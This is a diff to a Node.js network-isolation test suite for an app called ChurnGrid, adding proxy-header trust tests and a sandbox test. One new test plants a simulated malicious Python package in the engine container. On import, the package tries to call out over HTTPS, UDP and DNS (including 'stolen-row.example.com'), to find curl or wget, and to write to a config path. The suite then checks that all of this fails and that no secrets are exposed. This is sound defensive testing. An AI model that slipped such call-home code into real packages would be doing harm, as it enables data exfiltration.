@@ -2,9 +2,12 @@
 // Everything it makes has its own name, and is removed at the end.
 import { spawn } from 'node:child_process';
 import { createHash, randomBytes } from 'node:crypto';
+import { mkdtempSync, rmSync } from 'node:fs';
 import { request as http } from 'node:http';
 import { request as https } from 'node:https';
 import { createServer } from 'node:net';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
 import { makeTokenKeys, TokenMaker } from '../packages/tokens/src/index.ts';
 
 const name = `churngrid-nettest-${process.pid}`;
@@ -19,6 +22,7 @@ const freePort = () =>
   });
 const [httpsPort, httpPort] = [await freePort(), await freePort()];
 const SITE = 'churngrid.localhost';
+const backups = mkdtempSync(join(tmpdir(), 'churngrid-nettest-'));
 const env = {
   ...process.env,
   CHURNGRID_ADDRESS: `https://${SITE}`,
@@ -29,6 +33,9 @@ const env = {
   CHURNGRID_OWNER_PASSWORD: secret(),
   CHURNGRID_APP_PASSWORD: secret(),
   CHURNGRID_PRIVACY_PASSWORD: secret(),
+  CHURNGRID_BACKUP_PASSWORD: secret(),
+  CHURNGRID_BACKUP_KEY: randomBytes(32).toString('base64'),
+  CHURNGRID_BACKUP_FOLDER: backups,
   CHURNGRID_S3_SECRET: secret(),
   CHURNGRID_KEY: randomBytes(32).toString('base64'),
   CHURNGRID_TOKEN_PRIVATE_KEY: keys.privateKey,
@@ -89,9 +96,10 @@ const visit = (path, { method = 'GET', body, headers = {}, secure = true } = {})
     asked.on('error', (e) => done({ status: 0, headers: {}, text: String(e) }));
     asked.end(body);
   });
-const change = (path, body, headers = {}) =>
+const change = (path, body, headers = {}, secure = true) =>
   visit(path, {
     method: 'POST',
+    secure,
     body: JSON.stringify(body),
     headers: { origin: `https://${SITE}`, 'content-type': 'application/json', ...headers },
   });
@@ -108,6 +116,31 @@ const reachFromNode = async (service, host, port) =>
       `const s=require('net').connect(${port},'${host}');s.setTimeout(3000,()=>{console.log('silent');process.exit()});s.on('connect',()=>{console.log('open');process.exit()});s.on('error',e=>{console.log(e.code);process.exit()})`,
     ])
   ).output;
+
+let people = 0;
+/** Asks for an account, and says for itself where it comes from. */
+const signUp = async (claimed, secure = true) => {
+  const account = {
+    organisation: 'Harbour',
+    name: 'Marta',
+    email: `marta${++people}@harbour.example`,
+    password: 'otter bridge 42',
+  };
+  return (await change('/api/auth/sign-up', account, { 'x-forwarded-for': claimed }, secure)).status;
+};
+/** How often ChurnGrid took an address for the visitor's. */
+const counted = (address) =>
+  psql(
+    `select count(*) from churngrid.tries where encode(key, 'hex') = '${createHash('sha256').update(`address:${address}`).digest('hex')}'`,
+  );
+/** Starts the front door again behind a proxy, which is this computer. */
+const behindProxy = async (named) => {
+  Object.assign(env, { CHURNGRID_TRUSTED_PROXIES: named, CHURNGRID_FRONT: `http://${SITE}` });
+  const { ok, output } = await run(['up', '-d', '--no-deps', '--force-recreate', 'front']);
+  if (!ok) throw new Error(output.slice(-2000));
+  for (let i = 0; i < 60 && (await visit('/api/health', { secure: false })).status !== 200; i++)
+    await new Promise((next) => setTimeout(next, 500));
+};
 
 const closed = (got) => got !== 'open' && !got.includes('Traceback');
 const open = (got) => got === 'open';
@@ -129,6 +162,7 @@ const BY_THE_CLOCK = [
   'tidy-people',
   'tidy-sources',
   'tidy-webhooks',
+  'watch-installation',
   'wrap-keys',
 ];
 const tests = {
@@ -155,18 +189,9 @@ const tests = {
     (got) => got === `308 https://${SITE}/sign-in`,
   ],
   'somebody can ask for an account, and a made-up address for themselves is not believed': [
-    async () => {
-      const account = {
-        organisation: 'Harbour',
-        name: 'Marta',
-        email: 'marta@harbour.example',
-        password: 'otter bridge 42',
-      };
-      const { status } = await change('/api/auth/sign-up', account, { 'x-forwarded-for': '6.6.6.6' });
-      const key = createHash('sha256').update('address:6.6.6.6').digest('hex');
-      return `${status} ${await psql(`select count(*) > 0, count(*) filter (where encode(key, 'hex') = '${key}') from churngrid.tries`)}`;
-    },
-    (got) => got === '202 t|0',
+    async () =>
+      `${await signUp('6.6.6.6')} ${await counted('6.6.6.6')} ${await psql('select count(*) > 0 from churngrid.tries')}`,
+    (got) => got === '202 0 t',
   ],
   'another site cannot ask for a change': [
     async () => (await change('/api/auth/forgot', { email: 'a@b.example' }, { origin: 'https://evil.example' })).status,
@@ -212,6 +237,34 @@ const tests = {
   'the engine cannot look up a name outside': [() => reach('engine', 'example.com', 443), closed],
   'the engine cannot reach cloud metadata': [() => reach('engine', '169.254.169.254', 80), closed],
   'the engine cannot reach this computer': [() => reach('engine', 'host.docker.internal', 80), closed],
+  'a planted package that calls home from the engine gets nowhere (T-21)': [
+    async () => {
+      // As if a library had come with it: it is found by its name, runs when it is loaded, and tries every way it knows
+      const planted = `
+import http.client, socket, subprocess, urllib.request
+said = []
+def tried(what, work):
+    try:
+        work()
+        said.append(what + " got out")
+    except Exception as e:
+        pass
+socket.setdefaulttimeout(3)
+tried("https", lambda: urllib.request.urlopen("https://example.com", timeout=3))
+tried("an address", lambda: http.client.HTTPSConnection("1.1.1.1", timeout=3).request("GET", "/"))
+tried("udp", lambda: socket.socket(socket.AF_INET, socket.SOCK_DGRAM).connect(("1.1.1.1", 53)))
+tried("a name", lambda: socket.getaddrinfo("stolen-row.example.com", 443))
+tried("the guard", lambda: socket.create_connection(("guard", 8080), 3))
+tried("another program", lambda: subprocess.run(["sh", "-c", "command -v curl || command -v wget"], check=True, capture_output=True))
+tried("its own program", lambda: open("/env/planted.py", "w"))`;
+      const { output } = await python(
+        'engine',
+        `import os, sys\nos.makedirs("/tmp/planted_package", exist_ok=True)\nopen("/tmp/planted_package/__init__.py", "w").write(${JSON.stringify(planted)})\nsys.path.insert(0, "/tmp")\nimport planted_package\nprint(planted_package.said, bool(os.environ.get("CHURNGRID_TOKEN_PUBLIC_KEY")), [k for k in os.environ if "PASSWORD" in k or "SECRET" in k or "PRIVATE" in k])`,
+      );
+      return output;
+    },
+    (got) => got === '[] True []',
+  ],
   'the engine cannot see the database': [() => reach('engine', 'postgres', 5432), closed],
   'the engine cannot see the reader': [() => reach('engine', 'reader', 8000), closed],
   'the engine cannot see the guard': [() => reach('engine', 'guard', 8080), closed],
@@ -298,6 +351,26 @@ const tests = {
   ],
 };
 
+/** One after another, each with the front door started again. */
+const behind = {
+  'behind a proxy that is named, the visitor is whom it saw, and nobody further back is believed': [
+    async () => {
+      await behindProxy('10.0.0.0/8 172.16.0.0/12 192.168.0.0/16');
+      const status = await signUp('6.6.6.7, 198.51.100.8', false);
+      return `${status} ${await counted('198.51.100.8')} ${await counted('6.6.6.7')}`;
+    },
+    (got) => got === '202 1 0',
+  ],
+  'behind a proxy that is not the one named, no address is believed': [
+    async () => {
+      await behindProxy('203.0.113.10');
+      const status = await signUp('198.51.100.9', false);
+      return `${status} ${await counted('198.51.100.9')}`;
+    },
+    (got) => got === '202 0',
+  ],
+};
+
 const started = Date.now();
 let failed = 0;
 try {
@@ -326,6 +399,7 @@ try {
   const results = await Promise.all(
     Object.entries(tests).map(async ([what, [get, good]]) => ({ what, got: await get(), good })),
   );
+  for (const [what, [get, good]] of Object.entries(behind)) results.push({ what, got: await get(), good });
   for (const { what, got, good } of results) {
     const ok = good(got);
     if (!ok) failed++;
@@ -336,6 +410,7 @@ try {
   console.error(String(error.message ?? error));
 } finally {
   await run(['down', '--volumes', '--rmi', 'local', '--timeout', '1']);
+  rmSync(backups, { recursive: true, force: true });
 }
 console.log(`\n${failed ? `${failed} failed` : 'All passed'} in ${((Date.now() - started) / 1000).toFixed(0)}s`);
 process.exit(failed ? 1 : 0);
